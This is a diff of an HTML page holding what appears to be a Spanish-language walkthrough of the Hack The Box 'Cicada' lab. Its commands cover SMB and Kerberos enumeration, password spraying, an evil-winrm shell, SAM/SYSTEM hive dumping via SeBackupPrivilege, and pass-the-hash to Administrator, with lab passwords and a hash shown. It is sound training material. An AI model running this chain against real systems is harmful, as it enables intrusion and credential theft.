@@ -65,7 +65,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.b542c2069173a6437c963df33773ba9d7c9ad7e72d8efb53c86d0b8b4e219b56.css" integrity="sha256-tULCBpFzpkN8lj3zN3O6nXya1&#43;ctjvtTyG0Li04hm1Y=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -200,18 +200,18 @@
         <p>Partimos realizando un escaneo de los puertos abiertos de la máquina víctima de la siguiente forma.</p>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p- --open -sS -vvv --min-rate <span style="color:#a5d6ff">5000</span> -n -Pn 10.10.11.35 -oG allPorts
-</span></span></code></pre></div><img alt="Captura de Cicada Machine" width="701" height="405" decoding="async" src="/images/Pasted image 20250319233239.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Cicada Machine" width="701" height="405" decoding="async" src="/images/Pasted image 20250319233239.png">
 <p>Luego analizamos los puerto que fueron reportados de la siguiente forma:</p>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p53,88,135,139,389,445,464,593,636,3268,3269,5985,61330 -sCV 10.10.11.35
 </span></span></code></pre></div><p>Dándonos como información relevante el dominio: cicada.htb y CICADA-DC.cicada.htb</p>
 <p>añadimos cicada.htb al /etc/hosts</p>
-<img alt="Captura de Cicada Machine" width="543" height="208" loading="lazy" decoding="async" src="/images/Pasted image 20250319234500.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Cicada Machine" width="543" height="208" loading="lazy" decoding="async" src="/images/Pasted image 20250319234500.png">
 <p>Como tenemos el #Port88 (kerberos-sec) abierto, podemos realizar un ataque de fuerza bruta con kerbrute para realizar enumeración de usuarios válidos, con el siguiente comando:</p>
 <p><em>Comando:</em></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>kerbrute_linux_amd64 userenum -d cicada.htb --dc 10.10.11.35 /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
 </span></span></code></pre></div><p>Obteniendo dos usuarios válidos:
-<img alt="Captura de Cicada Machine" width="906" height="79" loading="lazy" decoding="async" src="/images/Pasted image 20250320003045.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Cicada Machine" width="906" height="79" loading="lazy" decoding="async" src="/images/Pasted image 20250320003045.png"></p>
 <p>Como tenemos usuarios podemos probarlos para ver recursos compartidos por SMB, ya que este servicio se encontraba abierto por el #Port445 (Defecto).</p>
 <p>Primeramente analizamos usuario y contraseñas nulas de las siguiente manera:</p>
 <p><strong>Comando:</strong></p>
@@ -220,7 +220,7 @@
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>netexec smb 10.10.11.35 -u <span style="color:#a5d6ff">&#39;guest&#39;</span> -p <span style="color:#a5d6ff">&#39;&#39;</span> --shares
 </span></span></code></pre></div><p>Obtenemos varios recursos compartidos, de los cuales tenemos permiso de lectura para dos:</p>
-<img alt="Captura de Cicada Machine" width="1243" height="231" loading="lazy" decoding="async" src="/images/Pasted image 20250320003817.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Cicada Machine" width="1243" height="231" loading="lazy" decoding="async" src="/images/Pasted image 20250320003817.png">
 <p>Listaremos el recurso HR conectandonos con smbclient y el usuario guest de la siguiente forma</p>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>smbclient <span style="color:#79c0ff">\\\\</span>10.10.11.35<span style="color:#79c0ff">\\</span>HR -U <span style="color:#a5d6ff">&#39;cicada.htb\guest%&#39;</span>
@@ -230,25 +230,25 @@
 </span></span><span style="display:flex;"><span>prompt off
 </span></span><span style="display:flex;"><span>recurse on
 </span></span><span style="display:flex;"><span>mget *
-</span></span></code></pre></div><img alt="Captura de Cicada Machine" width="1409" height="131" loading="lazy" decoding="async" src="/images/Pasted image 20250320004828.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Cicada Machine" width="1409" height="131" loading="lazy" decoding="async" src="/images/Pasted image 20250320004828.png">
 <p>Obtuvimos el archivo &ldquo;&lsquo;Notice from HR.txt&rsquo;&rdquo; el cual lo leemos y encontramos una contraseña por defecto: Cicada$M6Corpb*@Lp#nZp!8</p>
-<img alt="Captura de Cicada Machine" width="629" height="128" loading="lazy" decoding="async" src="/images/Pasted image 20250320004933.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Cicada Machine" width="629" height="128" loading="lazy" decoding="async" src="/images/Pasted image 20250320004933.png">
 <p>La almacenaremos en un archivo creado llamado pass</p>
 <p>Como tenemos un usuario válido y su contraseña ( user: guest , pass: null) podemos seguir enumerando usuarios con el siguiente comando:</p>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>impacket-lookupsid <span style="color:#a5d6ff">&#39;guest&#39;</span>@cicada.htb -no-pass
 </span></span></code></pre></div><p>Nota: -no-pass es igual a contraseña nula</p>
 <p>Obtenemos un output bastante grande:</p>
-<img alt="Captura de Cicada Machine" width="810" height="325" loading="lazy" decoding="async" src="/images/Pasted image 20250320005956.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Cicada Machine" width="810" height="325" loading="lazy" decoding="async" src="/images/Pasted image 20250320005956.png">
 <p>Pero a nosotros solo nos interesa los usuarios, que están justo al lado de SidTypeUser, por lo tanto filtraremos ese campo, y guardaremos los usuarios en un archivo llamado users.txt</p>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>impacket-lookupsid <span style="color:#a5d6ff">&#39;cicada.htb/guest&#39;</span>@cicada.htb -no-pass | grep <span style="color:#a5d6ff">&#39;SidTypeUser&#39;</span> | sed <span style="color:#a5d6ff">&#39;s/.*\\\(.*\) (SidTypeUser)/\1/&#39;</span> &gt; users.txt
 </span></span></code></pre></div><p>Obteniendo una lista grande de usuarios:</p>
-<img alt="Captura de Cicada Machine" width="227" height="259" loading="lazy" decoding="async" src="/images/Pasted image 20250320010228.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Cicada Machine" width="227" height="259" loading="lazy" decoding="async" src="/images/Pasted image 20250320010228.png">
 <p>Ahora con nuevos usuarios y una posible contraseña válida podemos intentar comprobar las credenciales con netexec de la siguiente forma:</p>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>netexec smb 10.10.11.35 -u users.txt -p pass --continue-on-success
-</span></span></code></pre></div><img alt="Captura de Cicada Machine" width="1554" height="262" loading="lazy" decoding="async" src="/images/Pasted image 20250320010538.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Cicada Machine" width="1554" height="262" loading="lazy" decoding="async" src="/images/Pasted image 20250320010538.png">
 <p>Teniendo como resultado que el usuario michael.wrightson y la contraseña Cicada$M6Corpb*@Lp#nZp!8 son válidas, por tanto volvemos a listar los recursos compartidos con las credenciales obtenidas:</p>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>netexec smb 10.10.11.35 -u <span style="color:#a5d6ff">&#39;michael.wrightson&#39;</span> -p <span style="color:#a5d6ff">&#39;Cicada$M6Corpb*@Lp#nZp!8&#39;</span> --shares
@@ -256,26 +256,26 @@
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>crackmapexec smb cicada.htb -u michael.wrightson -p <span style="color:#a5d6ff">&#39;Cicada$M6Corpb*@Lp#nZp!8&#39;</span> --users
 </span></span></code></pre></div><p>Obteniendo una posible contraseña válida <code>aRt$Lp#7t*VQ!3</code> para el usuario david.orelious :</p>
-<img alt="Captura de Cicada Machine" width="1735" height="255" loading="lazy" decoding="async" src="/images/Pasted image 20250320011522.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Cicada Machine" width="1735" height="255" loading="lazy" decoding="async" src="/images/Pasted image 20250320011522.png">
 <p>Agregamos la contraseña a pass, y verificamos los recursos compartidos con las nuevas credenciales:</p>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>netexec smb 10.10.11.35 -u <span style="color:#a5d6ff">&#39;david.orelious&#39;</span> -p <span style="color:#a5d6ff">&#39;aRt$Lp#7t*VQ!3&#39;</span> --shares
-</span></span></code></pre></div><img alt="Captura de Cicada Machine" width="1037" height="206" loading="lazy" decoding="async" src="/images/Pasted image 20250320014626.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Cicada Machine" width="1037" height="206" loading="lazy" decoding="async" src="/images/Pasted image 20250320014626.png">
 <p>Entramos a DEV:</p>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>smbclient <span style="color:#79c0ff">\\\\</span>10.10.11.35<span style="color:#79c0ff">\\</span>DEV -U <span style="color:#a5d6ff">&#39;david.orelious%aRt$Lp#7t*VQ!3&#39;</span>
 </span></span></code></pre></div><p>Descargamos todos los archivos de forma recursiva, obteniendo un archivo Backup_script.ps1 el cual contiene una contraseña en texto plano <code>Q!3@Lp#M6b*7t*Vt</code> que será agregada a nuestro archivo pass</p>
-<img alt="Captura de Cicada Machine" width="914" height="303" loading="lazy" decoding="async" src="/images/Pasted image 20250320014929.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Cicada Machine" width="914" height="303" loading="lazy" decoding="async" src="/images/Pasted image 20250320014929.png">
 <p>Probamos la contraseña con nuestra lista de usuarios creadas</p>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>netexec smb 10.10.11.35 -u users.txt -p <span style="color:#a5d6ff">&#39;Q!3@Lp#M6b*7t*Vt&#39;</span> --continue-on-success
 </span></span></code></pre></div><p>y obtenemos unas nuevas credenciales válidas:</p>
-<img alt="Captura de Cicada Machine" width="1244" height="74" loading="lazy" decoding="async" src="/images/Pasted image 20250320015305.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Cicada Machine" width="1244" height="74" loading="lazy" decoding="async" src="/images/Pasted image 20250320015305.png">
 <p>El usuario: <code>emily.oscars</code>  y la contraseña: <code>Q!3@Lp#M6b*7t*Vt</code></p>
 <p>Ahora listaremos los recursos compartidos para las nuevas credenciales:</p>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>netexec smb 10.10.11.35 -u <span style="color:#a5d6ff">&#39;emily.oscars&#39;</span> -p <span style="color:#a5d6ff">&#39;Q!3@Lp#M6b*7t*Vt&#39;</span> --shares
-</span></span></code></pre></div><img alt="Captura de Cicada Machine" width="1595" height="276" loading="lazy" decoding="async" src="/images/Pasted image 20250320020023.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Cicada Machine" width="1595" height="276" loading="lazy" decoding="async" src="/images/Pasted image 20250320020023.png">
 <p>Como vemos que el recurso C$ tiene permisos de lectura y escritura podemos utilizar el script evil-winrm para darnos una shell interactiva con el siguiente comando:</p>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm -u emily.oscars -p <span style="color:#a5d6ff">&#39;Q!3@Lp#M6b*7t*Vt&#39;</span> -i cicada.htb
@@ -283,7 +283,7 @@
 <p>Ahora nuestro foco es la escalada de privilegios para eso verificamos que privilegios tenemos con el usuario actual utilizando el siguiente comando:
 <strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>whoami /priv 
-</span></span></code></pre></div><img alt="Captura de Cicada Machine" width="707" height="261" loading="lazy" decoding="async" src="/images/Pasted image 20250320020752.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Cicada Machine" width="707" height="261" loading="lazy" decoding="async" src="/images/Pasted image 20250320020752.png">
 <p>Encontramos que tenemos el privilegio SeBackupPrivilege habilitado, el cual es tipico para cuentas administradoras o servicios que deban realizar backups, por lo cual puede acceder a información sensible, lo cual puede derivar a una escalada de privilegios de la siguiente manera</p>
 <p>La  SAM (Administrador de Cuentas de Seguridad) contiene información de las cuentas de usuario locales y la pertenencia a grupos, incluyendo sus contraseñas cifradas.
 La sección SYSTEM contiene la configuración general del sistema, como la clave de arranque del sistema necesaria para descifrar los hashes de contraseñas almacenados en SAM.</p>
@@ -299,12 +299,12 @@ La sección SYSTEM contiene la configuración general del sistema, como la clave
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>impacket-secretsdump -sam sam -system system local
 </span></span></code></pre></div><p>Teniendo como resultado lo siguiente, de lo cual nos interesa la parte de <code>2b87e7c93a3e8a0ea4a581937016f341</code>:</p>
-<img alt="Captura de Cicada Machine" width="1061" height="208" loading="lazy" decoding="async" src="/images/Pasted image 20250320021756.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Cicada Machine" width="1061" height="208" loading="lazy" decoding="async" src="/images/Pasted image 20250320021756.png">
 <p>Ahora con evil-winrm y con el hash que obtuvimos nos podemos conectar como administrador, y así obtener de manera exitosa la escalada de privilegios</p>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm -u Administrator -H 2b87e7c93a3e8a0ea4a581937016f341 -i cicada.htb
 </span></span></code></pre></div><p>y así finalmente pwneamos la máquina víctima.</p>
-<img alt="Captura de Cicada Machine" width="625" height="328" loading="lazy" decoding="async" src="/images/Pasted image 20250320022035.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Cicada Machine" width="625" height="328" loading="lazy" decoding="async" src="/images/Pasted image 20250320022035.png">
 
       </div>
 
